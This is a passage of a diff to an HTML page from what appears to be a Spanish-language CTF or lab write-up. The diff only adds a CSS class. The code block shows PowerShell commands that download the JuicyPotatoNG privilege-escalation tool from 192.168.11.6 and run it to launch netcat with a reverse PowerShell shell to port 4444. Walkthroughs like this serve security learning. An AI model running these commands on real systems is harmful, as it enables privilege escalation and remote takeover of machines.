 
 <p class="plain-text">Descargamos <a href="https://github.com/antonioCoco/JuicyPotatoNG">JuicyPotatoNG</a> y ejecutamos nuevamente netcat para enviar una shell</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">curl </span><span class="p">192.168.11.6/JuicyPotatoNG.exe </span><span class="c1">-o </span><span class="p">JuicyPotatoNG.exe
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight"><code><span class="p">PS C:\ProgramData&gt; </span><span class="am">curl </span><span class="p">192.168.11.6/JuicyPotatoNG.exe </span><span class="c1">-o </span><span class="p">JuicyPotatoNG.exe
 PS C:\ProgramData&gt; </span><span class="am">.\JuicyPotatoNG.exe </span><span class="c1">-t </span><span class="p">* </span><span class="c1">-p </span><span class="p">netcat.exe </span><span class="c1">-a </span><span class="az">'-e powershell 192.168.11.6 4444'</span><span class="p">
 
          JuicyPotatoNG
